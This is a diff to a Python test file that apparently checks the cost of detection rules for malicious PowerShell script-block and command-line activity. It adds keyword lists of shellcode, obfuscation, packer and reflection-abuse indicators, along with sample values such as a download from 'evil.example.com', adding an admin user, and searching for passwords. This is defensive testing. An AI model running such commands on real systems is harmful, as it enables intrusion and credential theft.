@@ -67,7 +67,9 @@ CASES = {
          "iex(", "new-object net.webclient", "invoke-expression", "invoke-webrequest",
          "iwr", "invoke-restmethod", "frombase64string", ".load(", "amsi", "addscript",
          "begininvoke", "languagemode", "fulllanguage", "fulllanguagemode",
-         "[powershell]::create()", "runspacefactory"],
+         "[powershell]::create()", "runspacefactory", "[system.reflection.assembly]::load",
+         "[Reflection.Assembly]::Load", "appdomain.currentdomain", "definedynamicassembly",
+         "definedynamicmodule", ".invoke("],
         [_two("add-type ", "dllimport ", FIELD_MAX), _fill("iex(", FIELD_MAX),
          _fill(".load(", FIELD_MAX), _fill("addscript ", FIELD_MAX),
          _fill("languagemode ", FIELD_MAX), _fill("invoke-expression ", FIELD_MAX)],
@@ -80,7 +82,9 @@ CASES = {
     ),
     "scriptblocktext_shellcodeindicators.py": (
         ["virtualalloc", "VirtualAlloc", "0x40", "page_execute", "PAGE_EXECUTE", "kernel32",
-         "0x90, 0x90", "\\x90\\x90", "intptr"],
+         "0x90, 0x90", "0x90,0x90", "0x90,", "0x90", "\\x90\\x90", "\\x90", "intptr", "IntPtr",
+         "marshal.copy", "Marshal.Copy", "rtlmovememory", "CopyMemory", "marshal.allochglobal",
+         "ntdll", "createthread"],
         [_fill("virtualalloc", FIELD_MAX), _fill("VirtualAlloc(", FIELD_MAX)],
     ),
     "scriptblocktext_networkiocs.py": (
@@ -89,15 +93,26 @@ CASES = {
         [_fill("a-", FIELD_MAX), _fill("ab-", FIELD_MAX), _fill("a", FIELD_MAX) + ".comx"],
     ),
     "scriptblocktext_obfuscationindicators.py": (
-        ["${", "}", "${}", "$", "{", "`I", "'a'+'b'", "-join", "-f '", "-enc"],
+        ["${", "}", "${}", "$", "{", "`I", "`", "`1", "'a'+'b'", "'a' + 'b'", "'", "+", "-join", "-Join",
+         "-f '", "-F\"", "-f", "-enc", "-EncodedCommand", "GzipStream", "frombase64string",
+         "FromBase64String", "IO.Compression", "io.compression", "deflatestream", "MemoryStream"],
         [_fill("${", FIELD_MAX), _fill("${a", FIELD_MAX)],
     ),
     "scriptblocktext_packerindicators.py": (
         ["${", "}", "aaaaa", "aaaaaaaaaa", "$", "{", "convertto-securestring",
          "ConvertTo-SecureString", "-key", "-Key", "securestringtobstr", "gzipstream",
-         "iex", "iex iex"],
+         "iex", "iex iex", "iexx", "invoke-expression", "io.compression.compressionmode",
+         "DeflateStream", "frombase64string", "memorystream", "[char[]]", "[char]$_", "%{[char]$_}",
+         "% { [char] $_ }", "[array]::reverse", ".Reverse()", "reverse", "-join [char[]]",
+         "get-variable", "Set-Variable", "new-variable"],
         [_fill("${", FIELD_MAX), _fill("${aaaaaaaaaaaaaaaaa", FIELD_MAX),
          _fill("convertto-securestring ", FIELD_MAX)],
+    ),
+    "scriptblocktext_reflectionabuse.py": (
+        ["system.reflection.assembly", "load(", "assembly", "[type]", "[Type]", "gettype(", "GetType(",
+         "gettype", ".invoke(", ".Invoke(", "invokemember(", "getmethod(", "GetField(", "getproperty(",
+         "getdelegateforcunctionpointer", "marshal.getdelegateforfunctionpointer", "delegate"],
+        [_fill("gettype", FIELD_MAX), _fill("[type", FIELD_MAX), _fill(".invoke", FIELD_MAX)],
     ),
     "commandline_extracted_creds.py": (
         ["net", "net ", "user", "user ", "use ", "\\\\srv\\c$", "/USER:", "schtasks", "/U",
@@ -352,6 +367,12 @@ _KEYWORD_VALUES = [
     "sqlite3 db .dump; dir /s *.pdf; findstr /s password *.key",
     "net user admin P@ss /add; schtasks /create /U bob /P pw; wmic /user:x /password:y; psexec -u a -p b",
     "iwr http://evil.example.com/a.ps1; resolve evil.info; 10.0.0.5",
+    "[Type]$t = $x.GetType(); $m.Invoke($null, 1); $t.InvokeMember('a'); $t.GetField('b'); $t.GetProperty('c')",
+    "Marshal.Copy($b, 0, [IntPtr]$p, 9); RtlMoveMemory; Marshal.AllocHGlobal(9); Marshal.GetDelegateForFunctionPointer",
+    "GzipStream IO.Compression.CompressionMode DeflateStream MemoryStream FromBase64String",
+    "'a' -join 'b'; '{0}' -f 'x'; powershell -enc AAAA",
+    "Invoke-Expression 1; iex 2; Set-Variable a; New-Variable b; Get-Variable c; $a.Reverse()",
+    "[Reflection.Assembly]::Load($b); [AppDomain]::CurrentDomain; DefineDynamicModule; RunspaceFactory; amsi",
 ]
 
 
@@ -396,3 +417,10 @@ def test_runs_that_cannot_be_text_are_ruled_out_cheaply(processor, name):
     rng = random.Random(11)  # noqa: S311 -- reproducible test data
     value = " ".join(base64.b64encode(rng.randbytes(18)).decode() for _ in range(300))
     assert _cost(_func(processor, NEW_DIR / name), value) < _cost(_func(processor, OLD_DIR / name), value) / 2
+
+
+@pytest.mark.parametrize("name", [f"scriptblocktext_{kind}.py" for kind in (
+    "obfuscationindicators", "packerindicators", "reflectionabuse", "shellcodeindicators")])
+def test_a_script_without_any_keyword_is_settled_cheaply(processor, name):
+    value = _fill("function Get-Report { param($Path) Write-Output (Test-Path $Path) }\n", FIELD_MAX)
+    assert _cost(_func(processor, NEW_DIR / name), value) < _cost(_func(processor, OLD_DIR / name), value) / 3
